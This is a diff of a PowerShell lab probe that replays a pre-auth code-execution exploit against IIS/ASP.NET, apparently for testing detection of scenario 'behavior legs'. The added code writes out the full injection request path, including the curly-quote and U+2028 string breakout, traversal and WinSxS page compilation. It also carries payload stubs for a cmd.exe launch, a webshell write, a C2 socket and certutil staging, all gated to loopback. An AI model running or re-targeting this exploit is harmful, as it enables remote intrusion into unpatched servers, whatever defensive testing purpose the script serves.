@@ -1,56 +1,94 @@
 # probe-nemesiis.ps1 — DE-FANGED NemesIIS (CVE-2026-142748) probe, scenario E (issue #35).
-# SBOB-DEMO: the pre-auth RCE is the #ExternalSource code-injection into the
-# classic ASP.NET dynamic-compilation pipeline (patched 2026-12-08, KEV
-# 2026-12-09). This replay targets ONLY http://127.0.0.1/ in the disposable lab
-# container and injects a watermarked marker payload per behavior leg.
-# HARD RULE (TDS §4): any non-loopback target or any non-loopback socket in
-# the injected payload fails the run.
+# SBOB-DEMO: replays the public PoC REQUEST SHAPE (dinosn/CVE-2026-142748 poc.py,
+# the shape Huntress saw in the wild): a single GET whose URL path breaks out of
+# the unescaped #ExternalSource("<path>",1) filename in the VB.NET that ASP.NET
+# generates for a page. Curly quotes (U+201C/U+201D, legal in file names unlike
+# ASCII ") and U+2028 in the URL path close the generated string; a legacy '...'
+# traversal plus cookieless path/query confusion gets a WinSxS default.aspx
+# compiled as VB.NET, and the injected Shared Sub New runs inside w3wp.exe.
+# This probe targets ONLY http://127.0.0.1/ in the disposable lab container and
+# injects a watermarked per-leg payload stub (loopback/local only).
+# HARD RULE (TDS §4): any non-loopback target or non-loopback socket fails the run.
 param(
   [Parameter(Mandatory = $true)][ValidateSet('b1-shell', 'b2-webshell', 'b3-c2', 'b4-staging')]
   [string]$Leg,
-  [string]$Target = 'http://127.0.0.1/',
-  [string]$OutMarker = 'C:\sbob-lab\probe-marker.txt'
+  [string]$Target = 'http://127.0.0.1/'
 )
 $ErrorActionPreference = 'Stop'
+$lab = 'C:\sbob-lab'
 
 # --- safety gate 1: loopback-only target -------------------------------------
-if ($Target -notmatch '^http://127\.0\.0\.1(:\d+)?/') {
-  throw "SAFETY (TDS §4): exploit probe refused non-loopback target '$Target'"
-}
+$m = [regex]::Match($Target, '^http://127\.0\.0\.1(?::(\d+))?/$')
+if (-not $m.Success) { throw "SAFETY (TDS §4): exploit probe refused non-loopback target '$Target'" }
+$port = if ($m.Groups[1].Success) { [int]$m.Groups[1].Value } else { 80 }
 
-# --- watermarked payload stubs (one per behavior leg; all loopback/local) ----
+# --- watermarked payload stubs (one per behavior leg; all loopback/local) -----
+# VB.NET string literals use curly quotes (the public PoC's trick: U+201C/U+201D
+# are legal in Windows file names and the URL path IS treated as a file path).
+$LQ = [string][char]0x201C
+$RQ = [string][char]0x201D
+function V([string]$s) { return $LQ + $s + $RQ }
 $payloads = @{
-  'b1-shell'   = 'System.Diagnostics.Process.Start("cmd.exe", "/c echo SBOB-DEMO-b1 > C:\\sbob-lab\\b1.txt");'
-  'b2-webshell'= 'System.IO.File.WriteAllText("C:\\inetpub\\wwwroot\\shell.aspx", "<%-- SBOB-DEMO b2 watermark, loopback-only --%>");'
-  'b3-c2'      = '$c = New-Object System.Net.Sockets.TcpClient("127.0.0.1", 8443); $c.Close();'
-  'b4-staging' = 'System.Diagnostics.Process.Start("certutil.exe", "-urlcache -f http://127.0.0.1/stage.dll C:\\Windows\\Temp\\stage.dll");'
+  'b1-shell'   = @('System.Diagnostics.Process.Start(' + (V 'cmd.exe') + ',' + (V '/c echo SBOB-DEMO-b1> C:\sbob-lab\b1-shell.marker.txt') + ')')
+  'b2-webshell'= @('System.IO.File.WriteAllText(' + (V 'C:\inetpub\wwwroot\shell.aspx') + ',' + (V '<%-- SBOB-DEMO b2 watermark, loopback-only --%>') + ')',
+                   'System.IO.File.WriteAllText(' + (V 'C:\sbob-lab\b2-webshell.marker.txt') + ',' + (V 'SBOB-DEMO-b2') + ')')
+  'b3-c2'      = @('Dim c=New System.Net.Sockets.TcpClient(' + (V '127.0.0.1') + ',8443):c.Close()',
+                   'System.IO.File.WriteAllText(' + (V 'C:\sbob-lab\b3-c2.marker.txt') + ',' + (V 'SBOB-DEMO-b3 loopback-sink') + ')')
+  'b4-staging' = @('System.Diagnostics.Process.Start(' + (V 'certutil.exe') + ',' + (V '-urlcache -f http://127.0.0.1/stage.dll C:\Windows\Temp\stage.dll') + ')',
+                   'System.IO.File.WriteAllText(' + (V 'C:\sbob-lab\b4-staging.marker.txt') + ',' + (V 'SBOB-DEMO-b4') + ')')
 }
 $payload = $payloads[$Leg]
-if ($payload -match '(?i)https?://(?!127\.0\.0\.1)') {
-  throw "SAFETY (TDS §4): payload contains a non-loopback URL"
+foreach ($line in $payload) {
+  if ($line -match '(?i)https?://(?!127\.0\.0\.1)') { throw "SAFETY (TDS §4): payload contains a non-loopback URL" }
 }
 
-# --- the exploit request: #ExternalSource directive in the page source -----
-# (shape per the public slcyber.io NemesIIS write-up; defanged payload above)
-$body = @"
-<%@ Page Language="C#" %>
-<%@ Import Namespace="System" %>
-<!--#ExternalSource file="C:\sbob-lab\payload.inc" -->
-<html><body>SBOB-DEMO probe</body></html>
-"@
-# ASP.NET compiles the injected source; our payload.inc carries the stub.
-$payloadInc = "// SBOB-DEMO watermark (scenario E, issue #35) — loopback/local only\n" +
-  "void Page_Load() { $payload }\n"
-$payloadInc | Set-Content -Path 'C:\sbob-lab\payload.inc' -Encoding UTF8
+# --- the injected VB.NET (skeleton per the public PoC; payload in Shared Sub New)
+$body = @(
+  ':' + $RQ + ',1)'
+  '#If P=0'
+  'End Sub'
+  'Shared Sub New'
+  'Dim r=HttpContext.Current.Response'
+) + $payload + @(
+  'r.Flush'
+  'r.End'
+  'End Sub'
+  'Sub R(__ctrl)'
+  '#Const P=1'
+  '#EndIf'
+)
+$enc = ($body | ForEach-Object { [Uri]::EscapeDataString($_) }) -join '%E2%80%A8'
 
-Write-Host "SBOB-DEMO probe leg=$Leg target=$Target (loopback-only, defanged)"
+# --- resolve the actual WinSxS ASP.NET WebAdmin component dir in this container
+$winsxs = (Get-ChildItem 'C:\Windows\WinSxS' -Directory -ErrorAction SilentlyContinue |
+  Where-Object { $_.Name -match '^(amd64|x86)_netfx4-aspnet_webadmin_' } |
+  Sort-Object { $_.Name.StartsWith('amd64') ? 0 : 1 }, Name | Select-Object -First 1).Name
+if (-not $winsxs) { throw 'no WinSxS netfx4-aspnet_webadmin component dir found in the lab container' }
+Write-Host "WinSxS component: $winsxs"
+
+# --- the exploit request path (shape per the public PoC) ----------------------
+$path = '/(X(A))/' + $enc + "'" + ('/...' * 8) + '/Windows/WinSxS/' + $winsxs + '/default.aspx/' + ('s' * 42) + '/..?' + ('\..' * 14) + '?x'
+
+Write-Host "SBOB-DEMO probe leg=$Leg target=$Target (loopback-only, defanged) pathLen=$($path.Length)"
+$req = "GET $path HTTP/1.1`r`nHost: 127.0.0.1:$port`r`nUser-Agent: sbob-demo-nemesiis-probe`r`nAccept: */*`r`nConnection: close`r`n`r`n"
 try {
-  $resp = Invoke-WebRequest -Uri $Target -Method POST -Body $body -ContentType 'text/aspx' -UseBasicParsing -TimeoutSec 15
-  Write-Host "probe HTTP $($resp.StatusCode)"
+  $c = New-Object System.Net.Sockets.TcpClient
+  $c.Connect('127.0.0.1', $port)   # hardcoded loopback: the validated target host
+  $s = $c.GetStream()
+  $bytes = [System.Text.Encoding]::ASCII.GetBytes($req)
+  $s.Write($bytes, 0, $bytes.Length)
+  $buf = New-Object byte[] 65536
+  $resp = New-Object System.Text.StringBuilder
+  while (($n = $s.Read($buf, 0, $buf.Length)) -gt 0) { [void]$resp.Append([System.Text.Encoding]::ASCII.GetString($buf, 0, $n)) }
+  $c.Close()
+  $head = ($resp.ToString() -split "`r`n")[0]
+  Write-Host "probe HTTP: $head"
 } catch {
-  # a 500 from dynamic compilation is the expected exploit-path signal; the
-  # injected payload still ran inside w3wp. Record and continue.
-  Write-Host "probe HTTP error (expected on exploit path): $($_.Exception.Message)"
+  # 400/500-class failures still mean the page was compiled (the injected
+  # Shared Sub New runs before ASP.NET raises its 'leading ..' error).
+  Write-Host "probe transport note: $($_.Exception.Message)"
 }
 Start-Sleep -Seconds 2
-if (Test-Path $OutMarker) { Write-Host "marker written: $(Get-Content $OutMarker -Raw)" }
+$marker = "$lab\$Leg.marker.txt"
+if (Test-Path $marker) { Write-Host "marker written: $(Get-Content $marker -Raw)" }
+else { Write-Host "no marker at $marker (leg did not execute)" }
